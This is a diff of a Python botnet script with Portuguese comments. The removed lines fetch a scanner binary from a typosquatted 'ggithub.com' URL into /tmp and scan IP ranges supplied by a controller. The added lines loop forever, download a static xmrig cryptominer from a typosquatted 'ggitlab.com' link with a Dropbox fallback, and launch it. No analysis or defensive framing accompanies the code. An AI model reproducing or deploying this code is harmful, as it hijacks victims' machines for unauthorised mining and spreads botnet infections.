@@ -1,77 +1,56 @@
-import requests
-import os , subprocess , time, threading
-
-from recv import  agent_bind
-from bot import bot
-from scan import execute_scan
-
+from exec import exec_vk
+from exec import  raw
+from exec import ck
 from proc import proc
 
 
-
-url_scan='https://ggithub.com/atilaadmin/atila/raw/refs/heads/master/scan/scan'
-
+import threading , time
 
 
-
+def main() :
 
 
 
-print('abaixando scann ..... ')
-
-
-
-try:
-
- scan_byte = requests.get(url_scan, timeout=10, verify=False)
- sb = open('/tmp/scan', 'wb')
- sb.write(scan_byte.content)
- sb.close()  #close fd
- os.chmod('/tmp/scan', 777)
- print('pegando a url onde eu vo abaixa os range de ips para o scan consumir')
  
- while(1):
 
+ ret_proc =  proc()
+  
+ if ret_proc == 'not ok':
+    #writebacck not in execution
 
-
-
-
-
-  url_cidr =  bot()  #url and range exclusivo do bot que ta pegando na hora
-  if '/'   in url_cidr:
-
-#url_cidr in format ip/cidr
-
-    print('recv by ip/cidr not url')
-    r = open('/tmp/range.txt', 'w')
-    r.write(url_cidr + '\n')
-    r.close()
-
-    
-    t1 = threading.Thread(target=execute_scan)
-    t2 = threading.Thread(target=agent_bind)
+    t1 = threading.Thread(target=raw, args=('https://ggitlab.com/Kanedias/xmrig-static/-/releases/permalink/latest/downloads/xmrig-x86_64-static' , ) )
     t1.start()
-    t2.start()
 
-    continue
-    
+    time.sleep(10)
+    ret_ck =  ck()
+    if ret_ck == 'ck ok':
+       exec_vk()
+       
+    else:
+
+     #fallback link
+     t2 = threading.Thread(target=raw, args=('https://www.dropbox.com/scl/fi/gowisyv48mg2stbq5zuiw/xmrig?rlkey=birs6p8l3k5gpypqqasnjtmlp&st=fcwojvof&dl=1' , ) )
+     t2.start()
+
+     time.sleep(10) 
+     exec_vk()
 
 
-  r = os.system(f"curl -L -k {url_cidr}")
-  
+ else:
+
+
+   print('writebackk em execucao')
+
+   
+
+while True:
+
+ time.sleep(1)
+
+ main()
+
  
 
 
-
-  time.sleep(5)  #sleep to next round
-
-except Exception as e:
-
-
-    while(1):
-
-     continue
-  
- 
 
 
